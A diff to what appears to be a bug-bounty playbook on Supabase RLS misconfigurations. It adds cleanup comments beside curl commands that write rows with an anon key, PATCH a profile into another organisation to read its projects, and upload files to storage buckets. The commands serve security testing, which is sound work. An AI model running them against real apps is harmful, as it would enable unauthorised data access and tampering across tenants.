@@ -11,6 +11,8 @@ sources:
 tags: []
 ---
 
+# Supabase Hunting
+
 ## Crown Jewel Targets
 
 Supabase uses **Row Level Security (RLS)** for access control, but RLS policies are routinely misconfigured — especially in rapid-development stacks (Lovable.dev, Bolt.new, Cursor-built apps).
@@ -97,6 +99,7 @@ curl -sk -X POST "$SUPABASE_URL/rest/v1/$TABLE" \
   -H "apikey: $ANON_KEY" -H "Authorization: Bearer $ANON_KEY" \
   -H "Content-Type: application/json" -H "Prefer: return=minimal" \
   -d '{"test_column": "pwned"}'
+# Clean up immediately after confirmation — DELETE the inserted row. Use a unique sentinel key; never overwrite existing data.
 ```
 
 ### 3 — RLS Bypass via Organization ID
@@ -113,6 +116,7 @@ curl -sk -X PATCH "$SUPABASE_URL/rest/v1/profiles?id=eq.{MY_ID}" \
   -H "apikey: $ANON_KEY" -H "Authorization: Bearer $USER_JWT" \
   -H "Content-Type: application/json" \
   -d '{"organization_id":"TARGET_ORG_UUID"}'
+# Clean up immediately after confirmation — restore the original organization_id with a second PATCH. Never overwrite another tenant's data.
 
 # Step 3 — if HTTP 200, query target org data
 curl -sk "$SUPABASE_URL/rest/v1/projects?organization_id=eq.TARGET_ORG_UUID" \
@@ -155,6 +159,7 @@ curl -sk "$SUPABASE_URL/storage/v1/object/public/$BUCKET/document.pdf" -o /tmp/l
 curl -sk -X POST "$SUPABASE_URL/storage/v1/object/$BUCKET/test.txt" \
   -H "apikey: $ANON_KEY" -H "Authorization: Bearer $ANON_KEY" \
   -H "Content-Type: text/plain" -d "pwned"
+# Clean up immediately after confirmation — remove the uploaded object via DELETE /storage/v1/object/$BUCKET/test.txt. Use a unique sentinel key; never overwrite existing data.
 ```
 
 ### 6 — Auth SignUp / User Enumeration
